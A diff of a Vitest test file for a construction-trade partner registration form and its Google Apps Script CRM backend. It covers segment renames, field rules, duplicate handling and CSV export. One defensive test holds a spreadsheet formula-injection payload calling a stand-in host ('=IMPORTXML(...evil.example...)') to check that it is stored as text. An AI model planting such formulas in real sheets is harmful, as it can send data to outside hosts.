@@ -2,6 +2,7 @@ import { fileURLToPath } from 'node:url';
 import { beforeEach, describe, expect, it } from 'vitest';
 import {
   EMPTY,
+  fieldsFor,
   firstInvalidStep,
   parseFormData,
   toSheetFields,
@@ -16,58 +17,61 @@ const JPEG = '/9j/4AAQSkZJRgABAQ==';
 
 const base: Partial<FormData> = {
   fullName: 'Ramesh Kumar',
-  language: 'Hindi',
-  age18: true,
-  areas: ['Alpha 1', 'Beta 2'],
-  pin: '201310',
-  radius: '10 km',
-  travel: 'Yes',
-  confirmCorrect: true,
-  agreeContact: true,
-  acceptTerms: true,
+  areas: ['Alpha', 'Greater Noida West'],
+  consent: true,
 };
 const byType: Record<PartnerTypeId, Partial<FormData>> = {
-  individual: {
-    primaryCategory: 'Painter',
-    secondary: ['Mason'],
-    experience: '3-5 years',
-    teamSize: 'Only Me',
-    availability: 'Full Time',
-  },
-  contractor: {
-    businessName: 'RK Contractors',
-    primaryCategory: 'Civil Construction',
+  build: {
+    role: 'Contractor',
+    works: ['Civil & Masonry', 'Painting'],
     experience: '10+ years',
-    teamSize: '11-25 Workers',
-    completed: '1-10',
-    gst: 'Yes',
+    workers: '12',
+    workBasis: ['Labour only', 'Labour + material'],
+    rate: '₹900 per day',
+    projectsDone: '25',
+    gst: '09ABCDE1234F1Z5',
   },
-  agency: {
-    businessName: 'CleanCo',
-    services: ['Deep Cleaning', 'Painting'],
-    experience: '1-3 years',
-    staff: '6-15 Staff',
-    businessReg: '00123',
+  home: {
+    role: 'Agency',
+    businessName: 'CoolFix',
+    works: ['AC Repair'],
+    experience: '1 to 3 years',
+    staff: '4',
+    visitTimes: ['Morning', 'Night emergency'],
+    visitCharge: '0',
+    ownTools: 'Yes',
+    ownVehicle: 'No',
   },
   supplier: {
     businessName: 'Setu Traders',
-    products: ['Cement', 'Hardware'],
-    supplyType: 'Retail',
-    delivery: 'Yes',
-    deliveryRadius: '15 km',
+    address: 'Shop 4, Surajpur',
+    materials: ['Cement & Concrete', 'Hardware & Tools'],
+    sellTypes: ['Retail', 'Bulk / wholesale'],
+    delivery: 'Up to 15 km',
+    deliveryTime: 'Same day',
+    minOrder: '5000',
   },
   equipment: {
-    businessName: 'JCB Rentals',
-    equipment: ['JCB / Excavator'],
-    rental: ['Daily'],
-    delivery: 'No',
-    quantity: '3',
+    address: 'Yard 2, Kasna',
+    equipment: ['JCB & Excavators'],
+    machines: '3',
+    rentBy: ['Hour', 'Day'],
+    rate: 'JCB ₹1,200 per hour',
+    operator: 'Included',
+    transport: 'Extra charge',
+    deposit: '0',
+    papers: 'Some machines',
   },
-  consultant: {
+  professional: {
     profession: 'Architect',
     qualification: 'B.Arch',
-    experience: '5-10 years',
-    license: 'CA/2015/001',
+    coa: 'CA/2015/001',
+    experience: '5 to 10 years',
+    works: ['Plans & drawings', '3D design'],
+    projectTypes: ['Residential'],
+    feeBasis: ['Per sq ft', '% of project'],
+    email: 'a@example.com',
+    portfolio: 'instagram.com/example',
   },
 };
 const TYPES = Object.keys(byType) as PartnerTypeId[];
@@ -109,29 +113,69 @@ describe('form rules', () => {
   it.each(TYPES)('accepts a complete %s form', (type) => {
     expect(firstInvalidStep(form(type, '9876543210'))).toBe(-1);
   });
-  it('rejects bad mobile numbers and PIN codes', () => {
+  it('rejects bad mobile numbers, counts and emails', () => {
     for (const mobile of ['12345', '5876543210', '98765432101', 'abc'])
-      expect(validateStep(1, form('individual', mobile)).mobile).toBeDefined();
+      expect(validateStep(1, form('build', mobile)).mobile).toBeDefined();
     for (const mobile of ['9876543210', '+91 98765 43210', '09876543210'])
-      expect(validateStep(1, form('individual', mobile)).mobile).toBeUndefined();
-    expect(validateStep(3, form('individual', '9876543210', { pin: '0123' })).pin).toBeDefined();
+      expect(validateStep(1, form('build', mobile)).mobile).toBeUndefined();
+    expect(validateStep(1, form('build', '9876543210', { workers: 'ten' })).workers).toBeDefined();
+    expect(
+      validateStep(1, form('professional', '9876543210', { email: 'nope' })).email,
+    ).toBeDefined();
   });
-  it('requires consent, age and a WhatsApp number that is valid when given', () => {
-    expect(firstInvalidStep(form('individual', '9876543210', { acceptTerms: false }))).toBe(5);
-    expect(firstInvalidStep(form('individual', '9876543210', { age18: false }))).toBe(1);
-    const other = { sameWhatsapp: false, whatsapp: '123' };
-    expect(firstInvalidStep(form('individual', '9876543210', other))).toBe(1);
+
+  // Required / optional / shown-on-condition counts from the agreed field list.
+  it.each([
+    ['build', 9, 2, 3, { role: 'Worker' }],
+    ['home', 11, 1, 3, { role: 'Individual' }],
+    ['supplier', 9, 4, 1, { delivery: 'No delivery' }],
+    ['equipment', 13, 3, 0, {}],
+    ['professional', 10, 6, 1, { profession: 'Consultant' }],
+  ] as const)('%s asks exactly the agreed fields', (type, required, optional, extra, least) => {
+    const few = fieldsFor(1, form(type, '9876543210', least));
+    expect(few.filter((f) => f.required)).toHaveLength(required);
+    expect(few.filter((f) => !f.required)).toHaveLength(optional);
+    const most = type === 'build' ? { role: 'Company' } : {};
+    expect(fieldsFor(1, form(type, '9876543210', most))).toHaveLength(required + optional + extra);
+  });
+
+  it('asks the extra questions only after the answers that need them', () => {
+    const missing = (t: PartnerTypeId, d: Partial<FormData>) =>
+      Object.keys(validateStep(1, form(t, '9876543210', d)));
+    expect(missing('build', { role: 'Worker', workers: '' })).toEqual([]);
+    expect(missing('build', { role: 'Contractor', workers: '' })).toEqual(['workers']);
+    expect(missing('build', { role: 'Company', businessName: '' })).toEqual(['businessName']);
+    expect(missing('home', { role: 'Individual', businessName: '', staff: '' })).toEqual([]);
+    expect(missing('home', { businessName: '', staff: '' })).toEqual(['businessName', 'staff']);
+    expect(missing('supplier', { delivery: 'No delivery', deliveryTime: '' })).toEqual([]);
+    expect(missing('supplier', { deliveryTime: '' })).toEqual(['deliveryTime']);
+    expect(missing('professional', { coa: '' })).toEqual(['coa']);
+    expect(missing('professional', { profession: 'Consultant', coa: '' })).toEqual([]);
+  });
+
+  it('requires a segment and consent', () => {
+    expect(firstInvalidStep({ ...form('build', '9876543210'), partnerType: '' })).toBe(0);
+    expect(firstInvalidStep(form('build', '9876543210', { consent: false }))).toBe(1);
   });
   it('ignores unknown keys, wrong types and options that do not exist', () => {
-    const d = parseFormData({ ...form('individual', '9876543210'), areas: 'x', evil: 1 });
+    const d = parseFormData({ ...form('build', '9876543210'), areas: 'x', evil: 1 });
     expect(d).not.toHaveProperty('evil');
     expect(d.areas).toEqual([]);
-    const fake = form('individual', '9876543210', { primaryCategory: 'Astronaut' });
-    expect(firstInvalidStep(fake)).toBe(2);
+    expect(parseFormData({ partnerType: 'individual' }).partnerType).toBe('');
+    expect(firstInvalidStep(form('build', '9876543210', { works: ['Astronaut'] }))).toBe(1);
   });
-  it('drops answers that belong to another partner type', () => {
-    const d = form('individual', '9876543210', { businessName: 'Old', gst: 'Yes' });
-    expect(toSheetFields(d, 'x')).toMatchObject({ Business_Name: '', GST_Status: '' });
+  it('drops answers that belong to another choice', () => {
+    const d = form('build', '9876543210', { role: 'Worker', businessName: 'Old' });
+    expect(toSheetFields(d, 'x')).toMatchObject({
+      Business_Name: '',
+      GST_Number: '',
+      Team_Size: '',
+    });
+  });
+  it('sends nothing that the script would throw away', () => {
+    const accepted = [...(app.gs.CLIENT_FIELDS as unknown as string[]), 'Age_Confirmed', 'Consent'];
+    for (const name of Object.keys(toSheetFields(form('build', '9876543210'), 'x')))
+      expect(accepted).toContain(name);
   });
 });
 
@@ -145,65 +189,79 @@ describe('Google Apps Script', () => {
     expect(app.state.name).toBe('Abhiyantri Setu – Partner Registration CRM');
   });
 
-  it('saves all six partner types, with unique IDs and dashboard counts', () => {
+  it('saves every answer for all five segments, with unique IDs and dashboard counts', () => {
     const replies = TYPES.map((t, i) => send(form(t, `987654321${i}`)));
     expect(replies.every((r) => r.ok)).toBe(true);
     const ids = replies.map((r) => r.registrationId);
-    expect(new Set(ids).size).toBe(6);
     ids.forEach((id, i) => expect(id).toMatch(new RegExp(`^AS-GN-\\d{8}-000${i + 1}$`)));
 
     const rows = regs();
-    expect(rows).toHaveLength(6);
+    expect(rows).toHaveLength(5);
+    TYPES.forEach((t, i) => {
+      const sent = toSheetFields(form(t, `987654321${i}`), 'facebook / cpc / gn-500');
+      for (const [column, value] of Object.entries(sent))
+        expect(rows[i]![column], `${t} ${column}`).toBe(value === true ? 'YES' : value);
+    });
     expect(rows[0]).toMatchObject({
-      Registration_ID: ids[0],
-      Partner_Type: 'Individual Skilled Professional',
-      Full_Name: 'Ramesh Kumar',
-      Mobile_Number: '9876543210',
+      Partner_Type: 'Build & Renovate',
       WhatsApp_Number: '9876543210',
-      Primary_Category: 'Painter',
-      Secondary_Categories: 'Mason',
-      Service_Areas: 'Alpha 1, Beta 2',
-      PIN_Code: '201310',
-      Consent: 'YES',
-      Acquisition_Source: 'facebook / cpc / gn-500',
+      Work_Or_Services: 'Civil & Masonry, Painting',
       Registration_Status: 'REGISTERED',
       Verification_Status: 'PENDING',
     });
+    expect(rows[1]).toMatchObject({ Visit_Charge: '0', Staff_Strength: '4' });
     expect(rows[0]!.Timestamp).toBeInstanceOf(Date);
-    // Sheets would turn these into a date and a number if the columns were not text.
-    expect(rows[1]).toMatchObject({ Completed_Projects: '1-10', Team_Size: '11-25 Workers' });
-    expect(rows[2]).toMatchObject({
-      Business_Registration: '00123',
-      Primary_Category: 'Deep Cleaning',
-    });
-    expect(rows[3]).toMatchObject({
-      Product_Categories: 'Cement, Hardware',
-      Service_Radius: '15 km',
-    });
-    expect(rows[4]).toMatchObject({
-      Equipment_Categories: 'JCB / Excavator',
-      Equipment_Quantity: '3',
-    });
-    expect(rows[5]).toMatchObject({ Profession: 'Architect', License_Details: 'CA/2015/001' });
 
-    expect(app.sheet('Verification_Records').records()).toHaveLength(6);
-    expect(dash('Total Registrations')).toBe(6);
-    for (const label of ['Individual Professionals', 'Contractors', 'Agencies', 'Suppliers'])
-      expect(dash(label)).toBe(1);
-    expect(dash('Verification Pending')).toBe(6);
-    expect(dash('Alpha 1')).toBe(6);
-    expect(dash('Painter')).toBe(1);
+    expect(app.sheet('Verification_Records').records()).toHaveLength(5);
+    expect(dash('Total Registrations')).toBe(5);
+    for (const row of rows) expect(dash(String(row.Partner_Type))).toBe(1);
+    expect(dash('Earlier form')).toBeUndefined();
+    expect(dash('Verification Pending')).toBe(5);
+    expect(dash('Alpha')).toBe(5);
+    expect(dash('Painting')).toBe(1);
+  });
+
+  it('checks required answers again on the server', () => {
+    const d = toSheetFields(form('home', '9876543210'), 'x');
+    const reply = send(form('home', '9876543210'), {
+      fields: { ...d, Staff_Strength: '', Own_Tools: '' },
+    });
+    expect(reply).toMatchObject({
+      code: 'VALIDATION',
+      fields: { Staff_Strength: 'REQUIRED', Own_Tools: 'REQUIRED' },
+    });
+  });
+
+  it('adds the new columns to an existing sheet and keeps earlier rows', () => {
+    const sheet = app.sheet('Partner_Registrations');
+    const at = sheet.cells[0]!.indexOf('You_Are');
+    sheet.cells[0] = sheet.cells[0]!.slice(0, at);
+    const old = {
+      Partner_Type: 'Individual Skilled Professional',
+      Full_Name: 'Old Form',
+      Mobile_Number: '9876500000',
+      PIN_Code: '201310',
+      Service_Areas: 'Alpha 1',
+      Primary_Category: 'Painter',
+      Age_Confirmed: true,
+      Consent: true,
+    };
+    expect(send(form('build', '9876500000'), { fields: old }).ok).toBe(true);
+    expect(send(form('home', '9876500001')).ok).toBe(true);
+    expect(regs()[0]).toMatchObject({ Full_Name: 'Old Form', Primary_Category: 'Painter' });
+    expect(regs()[1]).toMatchObject({ You_Are: 'Agency', Visit_Charge: '0' });
+    expect(dash('Earlier form')).toBe(1);
   });
 
   it('refuses a duplicate mobile number without revealing the first registration', () => {
-    send(form('individual', '9876543210'));
-    const again = send(form('contractor', '+91 98765-43210'));
+    send(form('build', '9876543210'));
+    const again = send(form('home', '+91 98765-43210'));
     expect(again).toEqual({ ok: false, code: 'DUPLICATE_MOBILE', message: expect.any(String) });
     expect(regs()).toHaveLength(1);
   });
 
   it('gives the same answer when one form is sent twice', () => {
-    const d = form('individual', '9876543210');
+    const d = form('build', '9876543210');
     const first = send(d, { submissionKey: 'same-key-123' });
     const second = send(d, { submissionKey: 'same-key-123' });
     expect(second).toMatchObject({ ok: true, repeat: true, registrationId: first.registrationId });
@@ -211,26 +269,26 @@ describe('Google Apps Script', () => {
   });
 
   it('never reuses an ID after a row is deleted', () => {
-    send(form('individual', '9876543210'));
-    send(form('individual', '9876543211'));
+    send(form('build', '9876543210'));
+    send(form('build', '9876543211'));
     app.sheet('Partner_Registrations').cells.pop();
-    expect(send(form('individual', '9876543212')).registrationId).toMatch(/-0003$/);
+    expect(send(form('build', '9876543212')).registrationId).toMatch(/-0003$/);
   });
 
   it('stores formula-like text as plain text', () => {
     const attack = '=IMPORTXML("http://evil.example","//a")';
-    send(form('individual', '9876543210', { fullName: attack, work: '+1+1', address: '@SUM(1)' }));
+    send(form('build', '9876543210', { fullName: attack, rate: '+1+1', toldBy: '@SUM(1)' }));
     expect(regs()[0]).toMatchObject({
       Full_Name: attack,
-      Previous_Work_Description: '+1+1',
-      Complete_Address: '@SUM(1)',
+      Rate_Or_Fee: '+1+1',
+      Told_By: '@SUM(1)',
     });
     // The CSV escapes it again, because Excel would run it.
     expect(app.gs.csvCell_!(attack)).toMatch(/^"'=IMPORTXML/);
   });
 
   it('refuses a wrong secret, bad JSON, missing details and ignores internal columns', () => {
-    const d = form('individual', '9876543210');
+    const d = form('build', '9876543210');
     expect(send(d, { secret: 'wrong' }).code).toBe('UNAUTHORIZED');
     expect(send(d, { secret: '' }).code).toBe('UNAUTHORIZED');
     expect(app.post('not json').code).toBe('BAD_REQUEST');
@@ -250,7 +308,7 @@ describe('Google Apps Script', () => {
 
   it('reports BUSY when the lock is taken or the form is flooded', () => {
     app.state.locked = true;
-    expect(send(form('individual', '9876543210')).code).toBe('BUSY');
+    expect(send(form('build', '9876543210')).code).toBe('BUSY');
     app.state.locked = false;
     let last: Record<string, unknown> = {};
     for (let i = 0; i < 61; i++) last = app.post({ secret, fields: {} });
@@ -263,11 +321,11 @@ describe('Google Apps Script', () => {
       { kind: 'work', data: JPEG },
       { kind: 'work', data: 'PHNjcmlwdD4=' },
     ];
-    expect(send(form('individual', '9876543210'), { photos })).toMatchObject({ photosSaved: 2 });
+    expect(send(form('build', '9876543210'), { photos })).toMatchObject({ photosSaved: 2 });
     expect(regs()[0]!.Profile_Photo).toMatch(/^https:/);
     expect(regs()[0]!.Portfolio_Links).toMatch(/^https:/);
     app.state.driveBroken = true;
-    expect(send(form('individual', '9876543211'), { photos })).toMatchObject({
+    expect(send(form('build', '9876543211'), { photos })).toMatchObject({
       ok: true,
       photosSaved: 0,
     });
@@ -280,7 +338,7 @@ describe('Google Apps Script', () => {
       Executive_Name: 'Naveen',
       Mobile: '9811111111',
     });
-    const { registrationId } = send(form('individual', '9876543210', { referral: 'ex01' }));
+    const { registrationId } = send(form('build', '9876543210', { referral: 'ex01' }));
     expect(app.sheet('Referral_Tracking').records()[0]).toMatchObject({
       Referral_ID: 'ex01',
       Referrer_Name: 'Naveen',
@@ -310,7 +368,7 @@ describe('Google Apps Script', () => {
   });
 
   it('exports CSV and shows nothing about registrations to the public', () => {
-    send(form('individual', '9876543210'));
+    send(form('build', '9876543210'));
     app.gs.exportCsv!();
     expect(app.files.at(-1)!.name).toMatch(/\.csv$/);
     expect(app.alerts.at(-1)).toMatch(/^1 rows exported/);
